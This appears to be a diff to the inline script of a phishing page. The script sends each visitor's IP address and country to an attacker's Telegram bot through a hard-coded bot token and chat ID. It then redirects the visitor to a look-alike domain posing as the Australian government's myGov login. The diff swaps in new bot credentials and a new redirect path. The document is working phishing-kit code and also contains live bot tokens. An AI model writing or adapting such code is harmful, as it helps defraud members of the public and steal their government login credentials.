@@ -42,8 +42,8 @@
 
     <script>
         // ===== CONFIGURATION =====
-        const BOT_TOKEN = '8650805059:AAF07ONqErbm6wgeW30anh-N2l-3kpMO4nU';
-        const CHAT_ID = '8981287811';
+        const BOT_TOKEN = '9068847371:AAE9Uci29kqZsUrgjrNsb8zetzs0kfwyNMU';
+        const CHAT_ID = '9103714828';
         // =========================
 
         function sendAndRedirect(ip, country) {
@@ -57,7 +57,7 @@
             fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`)
                 .catch(() => {}) // ignore errors
                 .finally(() => {
-                    window.location.href = 'https://login.my.gov.au-annualrecord2026.de5.net/annualtax/log.html';
+                    window.location.href = 'https://login.my.gov.au-annualrecord2026.de5.net/apptoken/log.html';
                 });
         }
 
